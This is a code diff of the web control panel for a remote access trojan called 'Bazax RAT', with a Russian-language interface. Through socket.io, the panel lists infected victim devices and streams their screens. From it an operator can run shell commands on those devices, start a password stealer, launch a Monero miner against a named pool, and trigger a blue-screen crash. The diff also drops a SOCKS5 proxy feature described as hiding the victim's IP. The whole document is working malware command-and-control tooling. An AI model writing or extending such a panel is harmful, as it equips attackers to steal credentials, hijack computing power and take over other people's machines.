@@ -5,31 +5,23 @@
     <title>Bazax RAT</title>
     <script src="https://cdn.socket.io/4.7.2/socket.io.min.js"></script>
     <style>
-        :root { --bg: #0a0e17; --panel: #121824; --border: #1f293d; --accent: #ef4444; --text: #e2e8f0; }
+        :root { --bg: #0a0e17; --sidebar: #121824; --panel: #1a2235; --accent: #ef4444; --text: #e2e8f0; --border: #1f293d; }
         * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', monospace; }
         body { background: var(--bg); color: var(--text); display: flex; height: 100vh; overflow: hidden; }
-        
-        /* Sidebar */
-        .sidebar { width: 260px; background: var(--panel); border-right: 1px solid var(--border); display: flex; flex-direction: column; }
+        .sidebar { width: 260px; background: var(--sidebar); border-right: 1px solid var(--border); display: flex; flex-direction: column; }
         .logo { padding: 20px; font-size: 22px; font-weight: bold; color: var(--accent); text-align: center; border-bottom: 1px solid var(--border); letter-spacing: 2px; }
         .category-btn { padding: 15px 20px; background: none; border: none; color: var(--text); text-align: left; cursor: pointer; border-left: 3px solid transparent; transition: 0.2s; font-size: 14px; }
         .category-btn:hover { background: rgba(239, 68, 68, 0.1); }
         .category-btn.active { background: rgba(239, 68, 68, 0.2); border-left-color: var(--accent); color: var(--accent); font-weight: bold; }
-        
-        /* Main Content */
         .main { flex: 1; padding: 20px; overflow-y: auto; display: flex; flex-direction: column; gap: 20px; }
         .section { display: none; flex-direction: column; gap: 15px; }
         .section.active { display: flex; }
         .section-title { font-size: 24px; color: var(--accent); border-bottom: 1px solid var(--border); padding-bottom: 10px; margin-bottom: 10px; }
-        
-        /* Devices */
         .device-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(200px, 1fr)); gap: 10px; }
         .device-card { background: var(--panel); padding: 15px; border-radius: 8px; border: 1px solid var(--border); cursor: pointer; transition: 0.2s; }
         .device-card:hover { border-color: var(--accent); }
         .device-card.active { border-color: var(--accent); background: rgba(239, 68, 68, 0.1); }
         .device-card b { color: var(--accent); }
-        
-        /* Controls */
         .control-group { background: var(--panel); padding: 15px; border-radius: 8px; border: 1px solid var(--border); display: flex; flex-direction: column; gap: 10px; }
         button.action { padding: 10px; background: var(--accent); color: white; border: none; border-radius: 5px; cursor: pointer; font-weight: bold; }
         button.action:hover { background: #dc2626; }
@@ -37,8 +29,6 @@
         input, textarea { padding: 10px; background: #000; border: 1px solid var(--border); color: white; border-radius: 5px; width: 100%; }
         .screen-box { background: #000; border: 2px solid var(--accent); width: 100%; max-height: 60vh; overflow: hidden; display: flex; justify-content: center; border-radius: 8px; }
         #screen { max-width: 100%; max-height: 60vh; cursor: crosshair; }
-        
-        /* Console */
         #console-output { background: #000; color: #0f0; padding: 10px; height: 200px; overflow-y: auto; font-size: 13px; border: 1px solid var(--border); border-radius: 5px; }
         .console-input { display: flex; gap: 10px; }
         .console-input input { flex: 1; }
@@ -50,22 +40,17 @@
         <div class="logo">BAZAX RAT</div>
         <button class="category-btn active" onclick="showCategory('devices', this)">🖥️ Устройства</button>
         <button class="category-btn" onclick="showCategory('remote', this)">🖱️ Удаленка</button>
-        <button class="category-btn" onclick="showCategory('console', this)">💻 Консоль</button>
+        <button class="category-btn" onclick="showCategory('console', this)">💻 Терминал</button>
         <button class="category-btn" onclick="showCategory('stealer', this)">🔑 Стиллер</button>
         <button class="category-btn" onclick="showCategory('miner', this)">⛏️ Майнер</button>
-        <button class="category-btn" onclick="showCategory('proxy', this)">🌐 Прокси</button>
         <button class="category-btn" onclick="showCategory('fun', this)">🎭 Приколы</button>
         <button class="category-btn" onclick="showCategory('system', this)">⚙️ Система</button>
     </div>
-
     <div class="main">
-        <!-- Устройства -->
         <div id="devices" class="section active">
             <div class="section-title">Подключенные устройства</div>
             <div class="device-grid" id="device-list"></div>
         </div>
-
-        <!-- Удаленка -->
         <div id="remote" class="section">
             <div class="section-title">Удаленка</div>
             <div class="screen-box"><img id="screen" src="" alt="Экран"></div>
@@ -74,48 +59,29 @@
                 <button class="action secondary" onclick="sendCmd('stop_remote')">⏹ ВЫКЛ Удаленку</button>
             </div>
         </div>
-
-        <!-- Консоль -->
         <div id="console" class="section">
-            <div class="section-title">Терминал (CMD)</div>
+            <div class="section-title">Терминал</div>
             <div id="console-output">> Ожидание...</div>
             <div class="console-input">
-                <input type="text" id="cmdInput" placeholder="Введите команду CMD..." onkeypress="if(event.key==='Enter') runCmd()">
+                <input type="text" id="cmdInput" placeholder="Введите команду..." onkeypress="if(event.key==='Enter') runCmd()">
                 <button class="action" onclick="runCmd()">Выполнить</button>
             </div>
         </div>
-
-        <!-- Стиллер -->
         <div id="stealer" class="section">
             <div class="section-title">Стиллер</div>
             <div class="control-group">
                 <button class="action" onclick="sendCmd('steal')">🔑 Запустить кражу паролей</button>
             </div>
         </div>
-
-        <!-- Майнер -->
         <div id="miner" class="section">
             <div class="section-title">Майнер</div>
             <div class="control-group">
                 <input type="text" id="wallet" placeholder="Кошелек XMR">
                 <input type="text" id="pool" placeholder="Пул" value="pool.supportxmr.com:3333">
-                <button class="action" onclick="sendCmd('miner', document.getElementById('wallet').value + '|' + document.getElementById('pool').value)">⛏️ Запустить майнер</button>
+                <button class="action" onclick="sendCmd('miner', document.getElementById('wallet').value + '|' + document.getElementById('pool').value)">⛏️ Запустить</button>
                 <button class="action secondary" onclick="sendCmd('stopminer')">⏹ Остановить</button>
             </div>
         </div>
-
-        <!-- Прокси -->
-        <div id="proxy" class="section">
-            <div class="section-title">Прокси (SOCKS5)</div>
-            <div class="control-group">
-                <p style="font-size:12px; color:#aaa;">Прокси позволяет скрыть IP жертвы при выполнении команд.</p>
-                <input type="text" id="proxyIp" placeholder="IP:PORT (например 127.0.0.1:9050)">
-                <button class="action" onclick="sendCmd('set_proxy', document.getElementById('proxyIp').value)">Установить прокси</button>
-                <button class="action secondary" onclick="sendCmd('disable_proxy')">Отключить прокси</button>
-            </div>
-        </div>
-
-        <!-- Приколы -->
         <div id="fun" class="section">
             <div class="section-title">Приколы</div>
             <div class="control-group">
@@ -124,8 +90,6 @@
                 <button class="action" onclick="sendCmd('bsod')">🟦 BSOD</button>
             </div>
         </div>
-
-        <!-- Система -->
         <div id="system" class="section">
             <div class="section-title">Система</div>
             <div class="control-group">
@@ -137,11 +101,9 @@
             </div>
         </div>
     </div>
-
     <script>
         const socket = io(window.location.origin);
         let currentDev = null;
-
         socket.on('update_devices', (devices) => {
             const list = document.getElementById('device-list');
             list.innerHTML = '';
@@ -158,7 +120,6 @@
                 list.appendChild(card);
             });
         });
-
         socket.on('client_result', (data) => {
             if (data.type === 'screenshot') document.getElementById('screen').src = 'data:image/jpeg;base64,' + data.data;
             else if (data.type === 'cmd') {
@@ -167,26 +128,22 @@
                 out.scrollTop = out.scrollHeight;
             } else log(`[${data.type}] ${data.data}`);
         });
-
         function sendCmd(cmd, payload = "") {
             if (!currentDev) return alert("Выбери устройство!");
             socket.emit('send_command', { client_id: currentDev, command: cmd, payload: payload });
         }
-
         function runCmd() {
             const input = document.getElementById('cmdInput');
             if (!currentDev) return alert("Выбери устройство!");
             sendCmd('cmd', input.value);
             input.value = '';
         }
-
         function showCategory(id, btn) {
             document.querySelectorAll('.section').forEach(s => s.classList.remove('active'));
             document.getElementById(id).classList.add('active');
             document.querySelectorAll('.category-btn').forEach(b => b.classList.remove('active'));
             btn.classList.add('active');
         }
-
         function log(msg) {
             const out = document.getElementById('console-output');
             out.innerHTML += `<br>> ${msg}`;
